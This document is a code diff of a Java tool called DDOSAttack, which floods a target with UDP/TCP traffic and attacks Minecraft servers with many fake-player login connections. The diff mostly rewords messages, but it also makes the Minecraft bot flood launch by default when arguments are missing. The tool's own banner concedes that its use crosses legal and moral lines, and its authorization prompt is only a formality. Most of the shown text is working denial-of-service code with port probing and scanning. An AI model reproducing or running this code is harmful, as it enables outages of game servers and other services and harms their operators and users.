@@ -57,7 +57,7 @@ class DDOSAttack {
         int totalWireBytes;
     }
 
-    // ==================== Statistics ====================
+    // ==================== Stats ====================
     static class Stats {
         final LongAdder sent = new LongAdder();
         final LongAdder bytesSent = new LongAdder();
@@ -115,7 +115,7 @@ class DDOSAttack {
         }
     }
 
-    // ==================== Error rate limiter ====================
+    // ==================== Error Rate Limiter ====================
     static class ErrorRateLimiter {
         final int maxPerSec;
         long windowStart;
@@ -144,7 +144,7 @@ class DDOSAttack {
         synchronized long suppressed() { return suppressed; }
     }
 
-    // ==================== Global rate limiter ====================
+    // ==================== Global Rate Limiter ====================
     static class GlobalRateLimiter {
         final double tokensPerSecond;
         final double maxTokens;
@@ -156,7 +156,7 @@ class DDOSAttack {
             if (secondsPerBurst > 0 && burstSize > 0) {
                 double tps = burstSize / secondsPerBurst;
                 if (tps < 0.001) {
-                    System.err.println("[!] rateLimit too large, tokensPerSecond floored at 0.001");
+                    System.err.println("[!] rateLimit too large, tokensPerSecond floored to 0.001");
                     tps = 0.001;
                 }
                 this.tokensPerSecond = tps;
@@ -247,7 +247,7 @@ class DDOSAttack {
         }
     }
 
-    // ==================== Probe result ====================
+    // ==================== Probe Result ====================
     static class ProbeResult {
         boolean tcpReachable = false;
         boolean tcpRefused = false;
@@ -255,9 +255,6 @@ class DDOSAttack {
         String tcpDetail = "";
         String udpDetail = "";
 
-        // Trigger scan when:
-        //   1. UDP explicitly unreachable (ICMP) -> port definitely closed
-        //   2. TCP explicitly refused + UDP timeout -> host online but target port likely closed
         boolean definitelyInvalid() {
             if (Boolean.FALSE.equals(udpReachable)) return true;
             if (tcpRefused && udpReachable == null) return true;
@@ -269,15 +266,14 @@ class DDOSAttack {
         }
     }
 
-    // ==================== Port probe ====================
+    // ==================== Port Probing ====================
     static ProbeResult probeTarget(String ip, int port, boolean tcpMode, Logger logger) {
         ProbeResult r = new ProbeResult();
 
-        // ---- TCP probe ----
         try (Socket s = new Socket()) {
             s.connect(new InetSocketAddress(ip, port), TCP_PROBE_TIMEOUT_MS);
             r.tcpReachable = true;
-            r.tcpDetail = "TCP connect succeeded";
+            r.tcpDetail = "TCP connection succeeded";
         } catch (SocketTimeoutException e) {
             r.tcpDetail = "TCP timeout (" + TCP_PROBE_TIMEOUT_MS + "ms)";
         } catch (ConnectException e) {
@@ -291,17 +287,16 @@ class DDOSAttack {
         if (tcpMode) {
             if (r.tcpRefused) {
                 r.udpReachable = Boolean.FALSE;
-                r.udpDetail = "skipped (TCP mode, TCP refused)";
+                r.udpDetail = "Skipped (TCP mode, TCP refused)";
             }
             return r;
         }
 
         if (r.tcpReachable) {
-            r.udpDetail = "skipped (TCP already reachable)";
+            r.udpDetail = "Skipped (TCP already reachable)";
             return r;
         }
 
-        // ---- UDP probe ----
         try (DatagramSocket ds = new DatagramSocket()) {
             ds.setSoTimeout(UDP_PROBE_TIMEOUT_MS);
             ds.connect(InetAddress.getByName(ip), port);
@@ -312,7 +307,7 @@ class DDOSAttack {
             try {
                 ds.receive(resp);
                 r.udpReachable = Boolean.TRUE;
-                r.udpDetail = "UDP got " + resp.getLength() + " bytes back";
+                r.udpDetail = "UDP received " + resp.getLength() + " byte response";
             } catch (SocketTimeoutException te) {
                 r.udpReachable = null;
                 r.udpDetail = "UDP no response (may be open but silent, or filtered)";
@@ -326,25 +321,25 @@ class DDOSAttack {
         } catch (SocketException e) {
             r.udpDetail = "UDP socket init failed: " + e.getMessage();
         } catch (IOException e) {
-            r.udpDetail = "UDP IO exception: " + e.getMessage();
+            r.udpDetail = "UDP IO error: " + e.getMessage();
         }
 
         return r;
     }
 
     static void printProbeResult(ProbeResult r, Logger logger) {
-        logger.log("    TCP: " + (r.tcpReachable ? "OPEN" : (r.tcpRefused ? "refused" : "not reachable"))
+        logger.log("    TCP: " + (r.tcpReachable ? "open" : (r.tcpRefused ? "refused" : "unreachable"))
                 + " (" + r.tcpDetail + ")");
         if (r.udpDetail != null && !r.udpDetail.isEmpty()) {
             String udpState;
-            if (Boolean.TRUE.equals(r.udpReachable)) udpState = "OPEN";
-            else if (Boolean.FALSE.equals(r.udpReachable)) udpState = "CLOSED (ICMP)";
-            else udpState = "UNKNOWN (timeout)";
+            if (Boolean.TRUE.equals(r.udpReachable)) udpState = "open";
+            else if (Boolean.FALSE.equals(r.udpReachable)) udpState = "closed (ICMP)";
+            else udpState = "unknown (timeout)";
             logger.log("    UDP: " + udpState + " (" + r.udpDetail + ")");
         }
     }
 
-    // ==================== Port scan ====================
+    // ==================== Port Scanning ====================
     static boolean checkTcpPort(String ip, int port) {
         try (Socket s = new Socket()) {
             s.connect(new InetSocketAddress(ip, port), SCAN_PORT_TIMEOUT_MS);
@@ -376,16 +371,16 @@ class DDOSAttack {
             }
         }
         long elapsed = System.currentTimeMillis() - startTime;
-        logger.log("[!] Scan complete, no open ports found (elapsed " + (elapsed / 1000.0) + "s)");
+        logger.log("[!] Scan complete, no open ports found (took " + (elapsed / 1000.0) + " s)");
         return -1;
     }
 
     static int promptAndScan(String ip, Logger logger, BufferedReader reader) {
         while (true) {
             logger.log("");
-            logger.log("[?] Choose scan mode:");
+            logger.log("[?] Select scan mode:");
             logger.log("[*] 1. Quick scan (common ports)");
-            logger.log("[*] 2. Full port scan (1-65535, time-consuming)");
+            logger.log("[*] 2. Full port scan (1-65535, slow)");
             logger.log("[*] 3. Custom range");
 
             System.out.print("[?] Enter option (1/2/3): ");
@@ -435,7 +430,7 @@ class DDOSAttack {
                     return -1;
                 }
             } else {
-                logger.log("[!] Please enter 1, 2, or 3");
+                logger.log("[!] Please enter 1, 2 or 3");
                 continue;
             }
 
@@ -464,11 +459,11 @@ class DDOSAttack {
             if ("y".equals(choice) || "yes".equals(choice)) {
                 int found = promptAndScan(ip, logger, reader);
                 if (found > 0) {
-                    logger.log("[+] Will use scan-discovered port: " + found);
+                    logger.log("[+] Will use discovered port: " + found);
                     return found;
                 }
                 while (true) {
-                    System.out.print("[?] Force send using original port " + originalPort + "? (y/n): ");
+                    System.out.print("[?] Use original port " + originalPort + " and force send? (y/n): ");
                     System.out.flush();
                     String force;
                     try {
@@ -479,7 +474,7 @@ class DDOSAttack {
                     if (force == null) return -1;
                     force = force.trim().toLowerCase();
                     if ("y".equals(force) || "yes".equals(force)) {
-                        logger.log("[*] Will force-send using original port " + originalPort);
+                        logger.log("[*] Will use original port " + originalPort + " and force send");
                         return originalPort;
                     } else if ("n".equals(force) || "no".equals(force)) {
                         logger.log("[>] User cancelled");
@@ -490,7 +485,7 @@ class DDOSAttack {
                 }
             } else if ("n".equals(choice) || "no".equals(choice)) {
                 while (true) {
-                    System.out.print("[?] Force send using original port " + originalPort + "? (y/n): ");
+                    System.out.print("[?] Use original port " + originalPort + " and force send? (y/n): ");
                     System.out.flush();
                     String force;
                     try {
@@ -501,7 +496,7 @@ class DDOSAttack {
                     if (force == null) return -1;
                     force = force.trim().toLowerCase();
                     if ("y".equals(force) || "yes".equals(force)) {
-                        logger.log("[*] Will force-send using original port " + originalPort);
+                        logger.log("[*] Will use original port " + originalPort + " and force send");
                         return originalPort;
                     } else if ("n".equals(force) || "no".equals(force)) {
                         logger.log("[>] User cancelled");
@@ -516,26 +511,42 @@ class DDOSAttack {
         }
     }
 
-    // ==================== Main (dispatcher) ====================
+    // ==================== Main (dispatch) ====================
     public static void main(String[] args) throws Exception {
-        // Detect --minecraft / --mc mode
-        boolean minecraftMode = false;
+        // 1. Detect --minecraft / --mc
         for (String a : args) {
             if ("--minecraft".equals(a) || "--mc".equals(a)) {
-                minecraftMode = true;
-                break;
+                runMinecraftMode();
+                return;
             }
         }
 
-        if (minecraftMode) {
+        // 2. Detect -h / --help
+        for (String a : args) {
+            if ("-h".equals(a) || "--help".equals(a)) {
+                printUsage();
+                return;
+            }
+        }
+
+        // 3. Try silent arg parse (no error printing)
+        Config cfg = new Config();
+        boolean ok;
+        PrintStream origErr = System.err;
+        try {
+            System.setErr(new PrintStream(new ByteArrayOutputStream()));
+            ok = parseArgs(args, cfg);
+        } finally {
+            System.setErr(origErr);
+        }
+
+        // 4. Args incomplete/invalid -> launch Minecraft GUI mode
+        if (!ok) {
             runMinecraftMode();
             return;
         }
 
-        // Original UDP/TCP mode
-        Config cfg = new Config();
-        if (!parseArgs(args, cfg)) return;
-
+        // 5. Args complete -> run UDP/TCP flood
         finalizeConfig(cfg);
         if (cfg.totalPackets <= 0) {
             System.err.println("[!] Traffic too small after finalization");
@@ -548,7 +559,7 @@ class DDOSAttack {
         if (cfg.bindLocal) {
             localAddresses = enumerateLocalAddresses();
             if (localAddresses.isEmpty()) {
-                logger.err("[!] No usable local addresses, --bind-local disabled");
+                logger.err("[!] No local addresses available, --bind-local disabled");
                 cfg.bindLocal = false;
             }
         }
@@ -566,9 +577,8 @@ class DDOSAttack {
 
         printSummary(cfg, logger);
 
-        // ==================== Port probe + scan fallback ====================
         if (cfg.noCheck) {
-            logger.log("[*] Port check skipped (--no-check)");
+            logger.log("[*] Skipped port probe (--no-check)");
         } else {
             logger.log("[*] Probing target " + cfg.targetIP + ":" + cfg.targetPort + " ...");
             ProbeResult probe = probeTarget(cfg.targetIP, cfg.targetPort, cfg.useTcp, logger);
@@ -576,15 +586,15 @@ class DDOSAttack {
 
             if (probe.definitelyInvalid()) {
                 if (cfg.strictCheck) {
-                    logger.err("[!] --strict-check: target port confirmed unreachable, aborting.");
-                    logger.err("    Use --no-check to skip this and force attack.");
+                    logger.err("[!] --strict-check: target port confirmed unreachable, exiting.");
+                    logger.err("    Use --no-check to skip probing and force attack.");
                     logger.close();
                     System.exit(1);
                 }
                 if (System.console() == null) {
-                    logger.err("[!] Target port confirmed unreachable and no TTY for interactive scan.");
-                    logger.err("    - Add --no-check to skip probe and force attack");
-                    logger.err("    - Or add --strict-check to abort on unreachable probe");
+                    logger.err("[!] Target port confirmed unreachable, and no TTY for interactive scan.");
+                    logger.err("    - Add --no-check to skip probing and force attack");
+                    logger.err("    - Or add --strict-check to explicitly exit when probe fails");
                     logger.close();
                     System.exit(1);
                 }
@@ -598,14 +608,13 @@ class DDOSAttack {
                 cfg.targetPort = resolved;
                 logger.log("[+] Final target port: " + cfg.targetPort);
             } else if (!probe.likelyReachable()) {
-                logger.log("[!] WARNING: target did not respond to TCP/UDP probe (ICMP may be filtered).");
-                logger.log("    Proceeding anyway...");
+                logger.log("[!] Warning: target did not respond to TCP/UDP probe (ICMP may be filtered by firewall).");
+                logger.log("    Continuing...");
             } else {
                 logger.log("[+] Target reachable.");
             }
         }
 
-        // ==================== Final confirmation ====================
         if (!confirmAttack(cfg, logger)) {
             logger.log("[>] User cancelled");
             logger.close();
@@ -625,20 +634,18 @@ class DDOSAttack {
     }
 
     // ====================================================================
-    // ==================== Minecraft fake player mode ====================
+    // ==================== Minecraft Bot Attack Mode ====================
     // ====================================================================
 
     static final int MC_PROTOCOL_VERSION = 757;   // 1.18.1
     static final int MC_DEFAULT_PORT = 25565;
 
-    // Minecraft target address
     static class MCAddr {
-        String host;  // original domain, used in Handshake packet
-        String ip;    // resolved IP, used for socket.connect
+        String host;
+        String ip;
         int port;
     }
 
-    // Minecraft statistics (thread-safe)
     static class MinecraftStats {
         final LongAdder success = new LongAdder();
         final LongAdder failed = new LongAdder();
@@ -646,10 +653,8 @@ class DDOSAttack {
         final AtomicLong counter = new AtomicLong(0);
     }
 
-    // Minecraft interactive reader
     static BufferedReader mcReader = new BufferedReader(new InputStreamReader(System.in));
 
-    // Clear screen (used in Minecraft mode)
     static void clearScreen() {
         try {
             if (System.getProperty("os.name").toLowerCase().contains("win")) {
@@ -660,7 +665,7 @@ class DDOSAttack {
         } catch (Exception ignored) {}
     }
 
-    // Run figlet; returns true on success
+    // Calls figlet, returns true on success
     static boolean runFiglet(String text) {
         try {
             Process p = new ProcessBuilder("figlet", text).start();
@@ -677,8 +682,10 @@ class DDOSAttack {
         }
     }
 
-    // Graphical UI: MMMM banner + warning + countdown + figlet
-    static void showMinecraftBanner() {
+    // ==================== GUI banner ====================
+    // Returns true = continue, false = cancel or EOF
+    static boolean showMinecraftBanner() {
+        // ---------- 1. MMM banner + severe warning ----------
         clearScreen();
         System.out.println("MMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMM   Sucodesu");
         System.out.println("M       MMM M       MMM MMM     MMM MM       MM   Sucodesu");
@@ -688,38 +695,52 @@ class DDOSAttack {
         System.out.println("M  MMMM   M M  MMMM   M M   MMM   M M   MMM   M   Sucodesu");
         System.out.println("M        MM M        MM MMM     MMM MM       MM   Sucodesu");
         System.out.println("MMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMMM   Sucodesu");
-        System.out.println("========================= SEVERE WARNING =========================");
-        System.out.println("You are crossing the legal and ethical boundary. Exit now, or wait 3s.");
+        System.out.println("========================= SEVERE WARNING ==================");
+        System.out.println("You have crossed the legal and moral boundaries. ");
         System.out.println("===========================================================");
-        try {
-            Thread.sleep(1000);
-            System.out.println("3");
-            Thread.sleep(1000);
-            System.out.println("2");
-            Thread.sleep(1000);
-            System.out.println("1");
-            Thread.sleep(1000);
-            System.out.println("Starting...");
-            Thread.sleep(1000);
-        } catch (InterruptedException ignored) {}
 
+        // ---------- 2. [Y/N] confirmation ----------
+        while (true) {
+            System.out.print("[?] Continue? [Y/N]: ");
+            System.out.flush();
+            String line;
+            try {
+                line = mcReader.readLine();
+            } catch (IOException e) {
+                return false;
+            }
+            if (line == null) return false;
+            line = line.trim().toLowerCase();
+            if (line.equals("y") || line.equals("yes")) {
+                break;
+            } else if (line.equals("n") || line.equals("no")) {
+                System.out.println("[>] User cancelled.");
+                return false;
+            } else {
+                System.out.println("[!] Please enter Y or N.");
+            }
+        }
+
+        // ---------- 3. Clear screen, try Figlet (use Figlet if available, else ASCII fallback) ----------
         clearScreen();
         if (!runFiglet("DDOS-Attack")) {
-            // figlet unavailable, fallback ASCII
             System.out.println(" ____  ____   ___  ____          _   _   _             _     ");
             System.out.println("|  _ \\|  _ \\ / _ \\/ ___|        / \\ | |_| |_ __ _  ___| | __ ");
             System.out.println("| | | | | | | | | \\___ \\ _____ / _ \\| __| __/ _` |/ __| |/ / ");
             System.out.println("| |_| | |_| | |_| |___) |_____/ ___ \\ |_| || (_| | (__|   <  ");
             System.out.println("|____/|____/ \\___/|____/     /_/   \\_\\__|\\__\\__,_|\\___|_|\\_\\ ");
         }
+
+        // ---------- 4. Separator + Author/GitHub  ----------
+        System.out.println("==================================================================");
         System.out.println("Author  : Su-StackTrace");
         System.out.println("GitHub  : https://github.com/BC-809/DDoS-Attack_t3g85hxb670.git");
+        System.out.println("==================================================================");
         System.out.println("");
-        System.out.println("Minecraft Java Edition fake player attack");
-        System.out.println("");
+
+        return true;
     }
 
-    // Interactive prompt
     static String mcPrompt(String prompt) throws IOException {
         System.out.print(prompt);
         System.out.flush();
@@ -763,7 +784,6 @@ class DDOSAttack {
         }
     }
 
-    // Address parsing: supports domain:port and ip:port
     static MCAddr parseMCAddr(String addrStr) throws Exception {
         String host;
         int port = MC_DEFAULT_PORT;
@@ -774,14 +794,14 @@ class DDOSAttack {
             try {
                 port = Integer.parseInt(addrStr.substring(idx + 1));
             } catch (NumberFormatException e) {
-                throw new Exception("Invalid port format, use domain:port format.");
+                throw new Exception("Invalid port format, use host:port format.");
             }
         } else {
             host = addrStr;
         }
 
         if (port < 1 || port > 65535) {
-            throw new Exception("Port must be between 1 and 65535.");
+            throw new Exception("Port must be between 1-65535.");
         }
 
         InetAddress addr;
@@ -798,12 +818,10 @@ class DDOSAttack {
         return mc;
     }
 
-    // Fake player name: Player_1, Player_2, ...
     static String nextBotName(MinecraftStats stats) {
         return "Player_" + stats.counter.incrementAndGet();
     }
 
-    // Minecraft protocol: VarInt encoding
     static byte[] encodeVarint(int value) {
         ByteArrayOutputStream out = new ByteArrayOutputStream();
         while (true) {
@@ -816,7 +834,6 @@ class DDOSAttack {
         return out.toByteArray();
     }
 
-    // Minecraft protocol: String encoding (length prefix + UTF-8 content)
     static byte[] encodeString(String s) {
         try {
             byte[] data = s.getBytes("UTF-8");
@@ -829,7 +846,6 @@ class DDOSAttack {
         }
     }
 
-    // Minecraft frame packing: VarInt length prefix + packet body
     static byte[] packMCFrame(byte[] packetData) {
         ByteArrayOutputStream out = new ByteArrayOutputStream();
         out.write(encodeVarint(packetData.length));
@@ -837,27 +853,24 @@ class DDOSAttack {
         return out.toByteArray();
     }
 
-    // Handshake packet
     static byte[] createHandshakePacket(String host, int port, int nextState) {
         ByteArrayOutputStream out = new ByteArrayOutputStream();
-        out.write(0x00);                              // Packet ID
-        out.write(encodeVarint(MC_PROTOCOL_VERSION)); // Protocol Version
-        out.write(encodeString(host));                // Server Address
-        out.write((port >> 8) & 0xFF);                // Server Port (high)
-        out.write(port & 0xFF);                       // Server Port (low)
-        out.write(encodeVarint(nextState));           // Next State (2 = login)
+        out.write(0x00);
+        out.write(encodeVarint(MC_PROTOCOL_VERSION));
+        out.write(encodeString(host));
+        out.write((port >> 8) & 0xFF);
+        out.write(port & 0xFF);
+        out.write(encodeVarint(nextState));
         return packMCFrame(out.toByteArray());
     }
 
-    // Login Start packet
     static byte[] createLoginStartPacket(String username) {
         ByteArrayOutputStream out = new ByteArrayOutputStream();
-        out.write(0x00);                        // Packet ID
-        out.write(encodeString(username));      // Username
+        out.write(0x00);
+        out.write(encodeString(username));
         return packMCFrame(out.toByteArray());
     }
 
-    // Single attack thread
     static void mcAttackThread(String host, int port, String ip, double rate,
                                 MinecraftStats stats, AtomicBoolean stop) {
         while (!stop.get()) {
@@ -881,7 +894,6 @@ class DDOSAttack {
                 stats.success.increment();
                 stats.bytes.add(payload.length);
 
-                // Keep connection briefly, then close
                 Thread.sleep(100);
             } catch (Exception e) {
                 stats.failed.increment();
@@ -901,11 +913,11 @@ class DDOSAttack {
         }
     }
 
-    // Minecraft mode main flow
     static void runMinecraftMode() throws Exception {
-        showMinecraftBanner();
+        if (!showMinecraftBanner()) {
+            return;
+        }
 
-        // ---------- Target address ----------
         MCAddr target = null;
         while (target == null) {
             String addrStr = mcPrompt("[?] Target server address (e.g. play.example.com:25565): ");
@@ -923,13 +935,11 @@ class DDOSAttack {
             }
         }
 
-        // ---------- Attack parameters ----------
-        int threadsCount = mcPromptInt("[?] Thread count (recommended 100-500): ", 1, 10000);
+        int threadsCount = mcPromptInt("[?] Attack thread count (recommended 100-500): ", 1, 10000);
         double duration = mcPromptDouble("[?] Attack duration (seconds): ", 0, null);
         double connRate = mcPromptDouble(
                 "[?] Connections per thread per second (default 10.0): ", 0, 10.0);
 
-        // ---------- Config summary ----------
         System.out.println();
         System.out.println("[*] Target: " + target.host + " ("
                 + target.ip + ":" + target.port + ")");
@@ -937,9 +947,8 @@ class DDOSAttack {
         System.out.println("[*] Duration: " + duration + " seconds");
         System.out.println("[*] Connections per thread per second: " + connRate);
 
-        // ---------- Final confirmation ----------
         System.out.println();
-        System.out.println("[!] Final warning: you are about to launch a fake player attack on the target Minecraft server.");
+        System.out.println("[!] Final warning: you are about to launch a bot attack on the target Minecraft server.");
         while (true) {
             String confirm = mcPrompt(
                     "[?] Confirm this is a server you are legally authorized to test (yes/no): ");
@@ -952,17 +961,15 @@ class DDOSAttack {
             System.out.println("[!] Please enter yes or no.");
         }
 
-        // ---------- Start attack ----------
         System.out.println();
-        System.out.println("[>] Starting " + threadsCount + " attack threads...");
+        System.out.println("[>] Launching " + threadsCount + " attack threads...");
 
         final MinecraftStats mcStats = new MinecraftStats();
         final AtomicBoolean stop = new AtomicBoolean(false);
 
-        // Ctrl+C graceful stop
         Runtime.getRuntime().addShutdownHook(new Thread(() -> {
             stop.set(true);
-            System.out.println("\n[!] Interrupt received.");
+            System.out.println("\n[!] Interrupt signal received.");
         }));
 
         Thread[] workers = new Thread[threadsCount];
@@ -974,10 +981,9 @@ class DDOSAttack {
             workers[i].start();
         }
 
-        System.out.println("[>] Attack started, running for " + duration
+        System.out.println("[>] Attack started, duration " + duration
                 + " seconds. Press Ctrl+C to stop early...");
 
-        // ---------- Main monitor ----------
         long startTime = System.currentTimeMillis();
         long endTime = startTime + (long)(duration * 1000);
         long nextReportTime = startTime + 5000;
@@ -992,7 +998,7 @@ class DDOSAttack {
                     long s = mcStats.success.sum();
                     long f = mcStats.failed.sum();
                     long b = mcStats.bytes.sum();
-                    System.out.printf("[>] Running %ds | Success: %d | Failed: %d | Data: %.1f KB%n",
+                    System.out.printf("[>] Elapsed %ds | Success: %d | Failed: %d | Data: %.1f KB%n",
                             elapsed, s, f, b / 1024.0);
                     nextReportTime = now + 5000;
                 }
@@ -1006,19 +1012,18 @@ class DDOSAttack {
             try { t.join(2000); } catch (InterruptedException ignored) {}
         }
 
-        // ---------- Final statistics ----------
         long elapsed = System.currentTimeMillis() - startTime;
         long s = mcStats.success.sum();
         long f = mcStats.failed.sum();
         long b = mcStats.bytes.sum();
         System.out.println();
-        System.out.printf("[>] Attack finished. Total attempts: %d | Success: %d | Failed: %d | "
+        System.out.printf("[>] Attack finished. Total connection attempts: %d | Success: %d | Failed: %d | "
                         + "Data: %.1f KB | Elapsed: %.2fs%n",
                 s + f, s, f, b / 1024.0, elapsed / 1000.0);
     }
 
     // ====================================================================
-    // ==================== Original UDP/TCP mode code ====================
+    // ==================== Original UDP/TCP Mode Code ====================
     // ====================================================================
 
     static final Set<String> NEGATIVE_VALUE_OPTIONS = new HashSet<>(Arrays.asList(
@@ -1045,7 +1050,7 @@ class DDOSAttack {
                 params.put(arg, args[i + 1]);
                 i++;
             } else if (isLong) {
-                System.err.println("[!] " + arg + " requires a value");
+                System.err.println("[!] " + arg + " missing argument value");
                 return false;
             } else {
                 params.put(arg, "true");
@@ -1159,11 +1164,11 @@ class DDOSAttack {
             String s = params.getOrDefault("-s", params.get("--src-port"));
             try { cfg.srcPortBase = Integer.parseInt(s); }
             catch (NumberFormatException e) {
-                System.err.println("[!] Invalid src-port: " + s);
+                System.err.println("[!] Invalid source port: " + s);
                 return false;
             }
             if (cfg.srcPortBase != -1 && (cfg.srcPortBase < 1 || cfg.srcPortBase > 65535)) {
-                System.err.println("[!] src-port must be -1 or 1-65535");
+                System.err.println("[!] Source port must be -1 or 1-65535");
                 return false;
             }
         }
@@ -1282,42 +1287,45 @@ class DDOSAttack {
 
     static void printUsage() {
         System.out.println("[+] Usage: java DDOSAttack -t <IP> -p <PORT> -g <GB> [options]");
-        System.out.println("    java DDOSAttack --minecraft            Minecraft fake player mode (interactive)");
+        System.out.println("    java DDOSAttack --minecraft            Minecraft bot attack mode (interactive)");
+        System.out.println("    Auto-enters Minecraft GUI when no args or incomplete args");
         System.out.println();
-        System.out.println("[+] Required:");
+        System.out.println("[+] Required arguments:");
         System.out.println("  -t, --target        Target IP");
         System.out.println("  -p, --port          Target port");
         System.out.println("  -g, --gb            Total traffic (GB)");
         System.out.println();
-        System.out.println("[+] Optional:");
-        System.out.println("  -P, --processes     Thread count (default 4)");
+        System.out.println("[+] Optional arguments:");
+        System.out.println("  -P, --processes     Threads (default 4)");
         System.out.println("  -T, --threads       Same as -P (alias)");
         System.out.println("  -b, --burst         Packets per burst (default 50)");
         System.out.println("  -r, --rate          Seconds per burst, global rate = burstSize/rate pps");
-        System.out.println("  -d, --duration      Duration in seconds (default 0 = until finished)");
+        System.out.println("  -d, --duration      Duration in seconds (default 0 = until done)");
         System.out.println("  -s, --src-port      Source port base, -1 = random (default -1)");
         System.out.println("  --size              Payload size (default UDP 1490, TCP 64)");
-        System.out.println("  --random-port       Randomize target port (UDP only)");
-        System.out.println("  --bind-local        Bind each thread to a different local IP");
+        System.out.println("  --random-port       Random target port (UDP only)");
+        System.out.println("  --bind-local        Bind a different local IP per thread");
         System.out.println("  --tcp               TCP connect flood (not SYN)");
-        System.out.println("  --vary / --no-vary  Payload variation (UDP only, default: on)");
+        System.out.println("  --vary / --no-vary  Payload variation (UDP only, enabled by default)");
         System.out.println("  -y, --yes           Skip interactive confirmation (for scripts / CI)");
-        System.out.println("  --no-check          Skip target port connectivity probe");
-        System.out.println("  --strict-check      Exit when port confirmed unreachable (no scan/attack)");
-        System.out.println("  --minecraft, --mc   Launch Minecraft fake player mode (interactive, graphical UI)");
+        System.out.println("  --no-check          Skip target port reachability probe");
+        System.out.println("  --strict-check      Exit when port is clearly unreachable (no scan/attack)");
+        System.out.println("  --minecraft, --mc   Launch Minecraft bot attack mode (interactive, with GUI)");
         System.out.println("  --log <file>        Log file path");
         System.out.println("  --max-retries       Max retries per packet (default 3)");
         System.out.println("  -h, --help          Show this help");
         System.out.println();
         System.out.println("[+] Notes:");
-        System.out.println("  * By default, a connectivity probe is run (TCP 1s + UDP 500ms).");
-        System.out.println("  * Scan is triggered when:");
-        System.out.println("    - UDP explicitly unreachable (ICMP), or");
-        System.out.println("    - TCP explicitly refused + UDP timeout (host online, port likely closed)");
-        System.out.println("  * Traffic accounting includes headers (UDP +28B, TCP +40B).");
-        System.out.println("  * Total attempts are strictly capped via CAS, never exceeds target.");
-        System.out.println("  * --yes is required when stdin is not a TTY.");
-        System.out.println("  * --minecraft mode uses graphical UI; other modes are pure command-line.");
+        System.out.println("  * No args or incomplete args -> auto-enter Minecraft GUI (no errors, no exit)");
+        System.out.println("  * Complete args -> run UDP/TCP flood flow");
+        System.out.println("  * By default, probes target once (TCP 1s + UDP 500ms).");
+        System.out.println("  * Port scan is triggered in these cases:");
+        System.out.println("    - UDP clearly ICMP unreachable, or");
+        System.out.println("    - TCP clearly refused + UDP timeout (host online, port likely closed)");
+        System.out.println("  * Traffic stats include headers (UDP +28B, TCP +40B).");
+        System.out.println("  * Total attempts strictly capped via CAS, never exceeds target.");
+        System.out.println("  * When stdin is not a TTY, --yes is required.");
+        System.out.println("  * --minecraft mode uses GUI, other modes are pure CLI.");
     }
 
     static void printSummary(Config cfg, Logger logger) {
@@ -1335,19 +1343,19 @@ class DDOSAttack {
                     + String.format("%.0f", cfg.burstSize / cfg.rateLimit) + " pps");
         }
         if (cfg.bindLocal) {
-            logger.log("[+] Per-thread local IP bind (Java cannot spoof source IP)");
+            logger.log("[+] Each thread binds a local IP (Java cannot spoof source IP)");
         }
-        logger.log("[+] Attempts strictly capped at " + cfg.totalPackets);
+        logger.log("[+] Strict max attempts: " + cfg.totalPackets);
     }
 
     static boolean confirmAttack(Config cfg, Logger logger) {
         if (cfg.assumeYes) return true;
         if (System.console() == null) {
-            logger.err("[!] No TTY detected, cannot prompt. Add -y/--yes for non-interactive use.");
+            logger.err("[!] No TTY detected, cannot prompt. For non-interactive use, add -y/--yes.");
             return false;
         }
         try {
-            System.out.print("\n[!] Confirm attack " + cfg.targetIP + ":" + cfg.targetPort
+            System.out.print("\n[!] Confirm attack on " + cfg.targetIP + ":" + cfg.targetPort
                     + " (yes/no): ");
             System.out.flush();
             BufferedReader reader = new BufferedReader(new InputStreamReader(System.in));
@@ -1652,21 +1660,21 @@ class DDOSAttack {
         double rate = elapsed > 0 ? sent / (elapsed / 1000.0) : 0;
 
         logger.log("");
-        logger.log("[=] done:");
-        logger.log("    packets sent:    " + sent);
-        logger.log("    packets dropped: " + dropped);
-        logger.log("    total attempts:  " + attempts + " / " + cfg.totalPackets);
-        logger.log("    total data:      " + String.format("%.4f", gb) + " GB");
-        logger.log("    elapsed:         " + String.format("%.2f", elapsed / 1000.0) + "s");
-        logger.log("    average rate:    " + String.format("%.1f", rate) + " pps");
-        logger.log("    errors:          bind=" + stats.errBind.longValue()
+        logger.log("[=] Done:");
+        logger.log("    Packets sent:     " + sent);
+        logger.log("    Packets dropped:  " + dropped);
+        logger.log("    Total attempts:   " + attempts + " / " + cfg.totalPackets);
+        logger.log("    Total data:       " + String.format("%.4f", gb) + " GB");
+        logger.log("    Elapsed:          " + String.format("%.2f", elapsed / 1000.0) + "s");
+        logger.log("    Average rate:     " + String.format("%.1f", rate) + " pps");
+        logger.log("    Errors:           bind=" + stats.errBind.longValue()
                 + " port-unreach=" + stats.errPortUnreach.longValue()
                 + " io=" + stats.errIO.longValue()
                 + " other=" + stats.errOther.longValue()
                 + " (log suppressed=" + stats.errorLimiter.suppressed() + ")");
         List<String> errs = stats.snapshotErrors();
         if (!errs.isEmpty()) {
-            logger.log("    recent errors:");
+            logger.log("    Recent errors:");
             for (String e : errs) logger.log("      " + e);
         }
     }
